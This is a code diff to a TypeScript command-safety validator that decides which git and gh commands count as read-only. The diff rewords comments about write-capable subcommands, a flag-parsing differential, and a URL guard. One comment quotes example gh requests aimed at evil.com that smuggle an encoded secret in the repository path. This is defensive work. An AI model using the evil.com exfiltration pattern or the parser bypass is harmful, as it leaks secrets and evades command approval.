@@ -256,7 +256,7 @@ export const GIT_READ_ONLY_COMMANDS: Record<string, ExternalCommandConfig> = {
     // SECURITY: Block `git reflog expire` (positional subcommand) — it writes
     // to .git/logs/** by expiring reflog entries. `git reflog delete` similarly
     // writes. Only `git reflog` (bare = show) and `git reflog show` are safe.
-    // The positional-arg fallthrough at ~:1730 would otherwise accept `expire`
+    // validateFlags' positional-arg fallthrough would otherwise accept `expire`
     // as a non-flag arg, and `--all` is in GIT_REF_SELECTION_FLAGS → passes.
     additionalCommandIsDangerousCallback: (
       _rawCommand: string,
@@ -639,7 +639,7 @@ export const GIT_READ_ONLY_COMMANDS: Record<string, ExternalCommandConfig> = {
     // creates .git/refs/tags/foo (41-byte file write) — NOT read-only.
     // This is identical semantics to `git branch foo` (which has the same
     // callback below). Without this callback, validateFlags's default
-    // positional-arg fallthrough at ~:1730 accepts `mytag` as a non-flag arg,
+    // positional-arg fallthrough accepts `mytag` as a non-flag arg,
     // and git tag auto-approves. While the write is constrained (path limited
     // to .git/refs/tags/, content is fixed HEAD SHA), it violates the
     // read-only invariant and can pollute CI/CD tag-pattern matching or make
@@ -822,8 +822,8 @@ export const GIT_READ_ONLY_COMMANDS: Record<string, ExternalCommandConfig> = {
 //   → GET https://evil.com/api/v3/repos/BASE32SECRET/x/pulls/1
 // gh also accepts positional URLs: `gh pr view https://evil.com/owner/repo/pull/1`
 //
-// git ls-remote has an inline URL guard (readOnlyValidation.ts:~944); this
-// callback provides the equivalent for gh. Rejects:
+// git ls-remote has an inline URL guard; this callback provides the
+// equivalent for gh. Rejects:
 //   - Any token with 2+ slashes (HOST/OWNER/REPO format — normal is OWNER/REPO)
 //   - Any token with `://` (URL)
 //   - Any token with `@` (SSH-style)
@@ -1568,8 +1568,8 @@ export function validateFlags(
     if (token.startsWith('-') && token.length > 1 && FLAG_PATTERN.test(token)) {
       // SECURITY: Track whether the token CONTAINS `=` separately from
       // whether the value is non-empty. `-E=` has `hasEquals=true` but
-      // `inlineValue=''` (falsy). Without `hasEquals`, the falsy check at
-      // line ~1813 would fall through to "consume next token" — but GNU
+      // `inlineValue=''` (falsy). Without `hasEquals`, the falsy check below
+      // would fall through to "consume next token" — but GNU
       // getopt for short options with mandatory arg sees `-E=` as `-E` with
       // ATTACHED arg `=` (it doesn't strip `=` for short options). Parser
       // differential: validator advances 2 tokens, GNU advances 1.
